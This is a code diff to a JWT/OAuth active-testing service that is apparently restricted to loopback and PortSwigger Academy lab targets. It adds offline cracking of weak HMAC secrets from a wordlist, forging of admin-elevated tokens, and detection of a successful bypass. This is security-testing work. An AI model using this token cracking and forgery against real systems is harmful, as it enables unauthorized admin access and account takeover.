@@ -1,11 +1,10 @@
-"""Bounded active confirmation and replay for JWT and OAuth 2.0 loopback labs."""
+"""Bounded active confirmation and replay for JWT and OAuth 2.0 loopback & Academy labs."""
 
 from __future__ import annotations
 
 import base64
 import hashlib
 import hmac
-import ipaddress
 import json
 import re
 import threading
@@ -46,12 +45,26 @@ from app.rag.jwt_oauth_query import (
 )
 from app.rag.logic_notes import LogicIndexError
 from app.services.active_http_transport import active_http_client, copy_request_headers
+from app.services.authorization_target_policy import is_loopback_or_academy
 from app.services.http_normalizer import header_entries, media_type
 
-_LOOPBACK_HOSTS = {"127.0.0.1", "localhost", "::1"}
 _MAX_PLANS = 256
 _MAX_RUNS = 256
-_WEAK_HMAC_SECRETS = ("secret", "changeme")
+_FALLBACK_WEAK_HMAC_SECRETS = ("secret1", "secret", "changeme")
+_COMMON_WEAK_HMAC_SECRETS = (
+    "secret1",
+    "secret",
+    "changeme",
+    "password",
+    "123456",
+    "jwt_secret",
+    "supersecret",
+    "admin",
+    "secretkey",
+    "mysecret",
+    "key",
+    "test",
+)
 _ATTACKER_ORIGIN = "https://attacker.example"
 _SENSITIVE = ("password", "client_secret", "secret", "authorization", "cookie")
 _BUG_LOGIC_IDS = {
@@ -674,17 +687,35 @@ class JwtOauthActiveService:
         # 3. Weak HMAC / kid path injection
         alg = str(token.header.get("alg", ""))
         if alg.upper().startswith(("HS", "RS", "PS", "ES")):
+            discovered_secret = _discover_weak_hmac_secret(token)
+            target_hmac_alg = (
+                alg.upper() if alg.upper() in {"HS256", "HS384", "HS512"} else "HS256"
+            )
+            ordered_secrets: list[str] = []
+            if discovered_secret is not None:
+                ordered_secrets.append(discovered_secret)
+            for candidate_secret in _FALLBACK_WEAK_HMAC_SECRETS:
+                if candidate_secret not in ordered_secrets:
+                    ordered_secrets.append(candidate_secret)
             weak_specs = []
-            for idx, secret in enumerate(_WEAK_HMAC_SECRETS, start=1):
-                forged = _sign_hs256(
-                    {**token.header, "alg": "HS256"}, elevated, secret.encode()
+            for idx, secret in enumerate(ordered_secrets[:3], start=1):
+                forged = _sign_hmac(
+                    {**token.header, "alg": target_hmac_alg},
+                    elevated,
+                    secret.encode(),
+                    target_hmac_alg,
+                )
+                note = (
+                    f"{target_hmac_alg} signed with offline-verified secret '{secret}'"
+                    if secret == discovered_secret
+                    else f"{target_hmac_alg} signed with weak secret '{secret}'"
                 )
                 weak_specs.append(
                     (
                         f"jwt_weak_hmac_or_alg_confusion-1-v{idx}",
-                        f"HS256 signed with weak secret '{secret}'",
+                        note,
                         forged,
-                        f"sign elevated claims with HS256 secret '{secret}'",
+                        f"sign elevated claims with {target_hmac_alg} secret '{secret}'",
                     )
                 )
             items.append(
@@ -1119,24 +1150,52 @@ class JwtOauthActiveService:
 
     @staticmethod
     def _validate_target(transaction: HttpTransaction) -> None:
-        try:
-            parts = urlsplit(transaction.request.url)
-            host = (parts.hostname or "").lower()
-            is_loopback = (
-                host in _LOOPBACK_HOSTS or ipaddress.ip_address(host).is_loopback
-            )
-        except ValueError:
-            parts = urlsplit("")
-            is_loopback = False
-        if parts.scheme not in {"http", "https"} or not is_loopback:
+        if not is_loopback_or_academy(transaction.request.url):
             raise JwtOauthActiveError(
                 "JWT_OAUTH_ACTIVE_LOCAL_ONLY",
-                "JWT/OAuth active testing supports loopback lab targets only.",
+                "JWT/OAuth active testing supports loopback lab and PortSwigger Academy targets only.",
             )
 
 
 def _b64url_encode(data: bytes) -> str:
     return base64.urlsafe_b64encode(data).rstrip(b"=").decode("ascii")
+
+
+def _b64url_decode(segment: str) -> bytes | None:
+    if not segment:
+        return None
+    padded = segment + "=" * (-len(segment) % 4)
+    try:
+        return base64.urlsafe_b64decode(padded.encode("ascii"))
+    except ValueError:
+        return None
+
+
+def _hmac_digestmod(alg: str):
+    return {
+        "HS256": hashlib.sha256,
+        "HS384": hashlib.sha384,
+        "HS512": hashlib.sha512,
+    }.get(alg.upper())
+
+
+def _discover_weak_hmac_secret(token: JwtTokenObservation) -> str | None:
+    alg = str(token.header.get("alg", "")).upper()
+    digestmod = _hmac_digestmod(alg)
+    if digestmod is None:
+        return None
+    parts = token.raw_token.split(".")
+    if len(parts) != 3 or not parts[2]:
+        return None
+    sig_bytes = _b64url_decode(parts[2])
+    if sig_bytes is None:
+        return None
+    signing_input = f"{parts[0]}.{parts[1]}".encode("ascii")
+    for secret in _COMMON_WEAK_HMAC_SECRETS:
+        expected = hmac.new(secret.encode("utf-8"), signing_input, digestmod).digest()
+        if hmac.compare_digest(expected, sig_bytes):
+            return secret
+    return None
 
 
 def _build_jwt(header: dict, payload: dict, *, signature: bytes) -> str:
@@ -1152,12 +1211,17 @@ def _build_jwt_raw_sig(header: dict, payload: dict, raw_sig: str) -> str:
     return f"{h}.{p}.{raw_sig}"
 
 
-def _sign_hs256(header: dict, payload: dict, secret: bytes) -> str:
+def _sign_hmac(header: dict, payload: dict, secret: bytes, alg: str = "HS256") -> str:
+    digestmod = _hmac_digestmod(alg) or hashlib.sha256
     h = _b64url_encode(json.dumps(header, separators=(",", ":")).encode("utf-8"))
     p = _b64url_encode(json.dumps(payload, separators=(",", ":")).encode("utf-8"))
     signing_input = f"{h}.{p}".encode("ascii")
-    sig = hmac.new(secret, signing_input, hashlib.sha256).digest()
+    sig = hmac.new(secret, signing_input, digestmod).digest()
     return f"{h}.{p}.{_b64url_encode(sig)}"
+
+
+def _sign_hs256(header: dict, payload: dict, secret: bytes) -> str:
+    return _sign_hmac(header, payload, secret, "HS256")
 
 
 def _elevated_payload(payload: dict[str, object]) -> dict[str, object]:
@@ -1172,6 +1236,11 @@ def _elevated_payload(payload: dict[str, object]) -> dict[str, object]:
         updated["is_admin"] = True
     if "isAdmin" in updated:
         updated["isAdmin"] = True
+    if "sub" in updated and str(updated["sub"]).lower() not in {
+        "admin",
+        "administrator",
+    }:
+        updated["sub"] = "administrator"
     if not any(k in updated for k in ("role", "roles", "admin", "is_admin", "isAdmin")):
         updated["role"] = "admin"
         updated["sub"] = "administrator"
@@ -1404,24 +1473,32 @@ def _evaluate_response(
             signals,
             f"Endpoint rejected the mutated JWT with HTTP {mutated.status_code}.",
         )
+    base_loc = baseline.headers.get("location", "").lower()
+    mut_loc = mutated.headers.get("location", "").lower()
+    if (
+        mutated.status_code in {302, 303, 307}
+        and "/admin" in mut_loc
+        and "/login" not in mut_loc
+        and (baseline.status_code in {401, 403} or "/login" in base_loc)
+    ):
+        signals.append("jwt_bypass_redirect_accepted")
+        return (
+            True,
+            signals,
+            f"Endpoint accepted mutated JWT ({variant.label}) and redirected to admin location ({mutated.status_code}).",
+        )
     if mutated.status_code == 200 and _looks_authenticated_success(mut_text):
-        # For elevation variants, ensure privilege escalated or baseline was 401/403 or unprivileged
-        elevated_in_mut = bool(
-            re.search(
-                r'"role"\s*:\s*"admin"|"is_admin"\s*:\s*true|"admin"\s*:\s*true',
-                mut_text,
-                re.I,
-            )
+        elevation_pattern = (
+            r'"role"\s*:\s*"admin"|"is_admin"\s*:\s*true|"admin"\s*:\s*true'
+            r'|"sub"\s*:\s*"admin(?:istrator)?"'
+            r"|admin panel|your username is:\s*administrator|congratulations, you solved|/admin/delete"
         )
-        elevated_in_base = bool(
-            re.search(
-                r'"role"\s*:\s*"admin"|"is_admin"\s*:\s*true|"admin"\s*:\s*true',
-                base_text,
-                re.I,
-            )
-        )
-        if baseline.status_code in {401, 403} or (
-            elevated_in_mut and not elevated_in_base
+        elevated_in_mut = bool(re.search(elevation_pattern, mut_text, re.I))
+        elevated_in_base = bool(re.search(elevation_pattern, base_text, re.I))
+        if (
+            baseline.status_code in {401, 403}
+            or (baseline.status_code in {302, 303, 307} and "/login" in base_loc)
+            or (elevated_in_mut and not elevated_in_base)
         ):
             signals.append("jwt_bypass_accepted")
             return (
@@ -1450,7 +1527,17 @@ def _is_error_response(response: httpx.Response) -> bool:
     if response.status_code >= 400:
         return True
     lowered = response.text.lower()
-    return '"status":"error"' in lowered or '"error":' in lowered
+    if '"status":"error"' in lowered or '"error":' in lowered:
+        return True
+    return any(
+        marker in lowered
+        for marker in (
+            "admin interface only available",
+            "invalid jwt",
+            "invalid signature",
+            "unauthorized access",
+        )
+    )
 
 
 def _looks_authenticated_success(body: str) -> bool:
@@ -1468,6 +1555,9 @@ def _looks_authenticated_success(body: str) -> bool:
             '"sub":',
             '"user":',
             "logged in",
+            "admin panel",
+            "your username is:",
+            "congratulations, you solved",
         )
     )
 
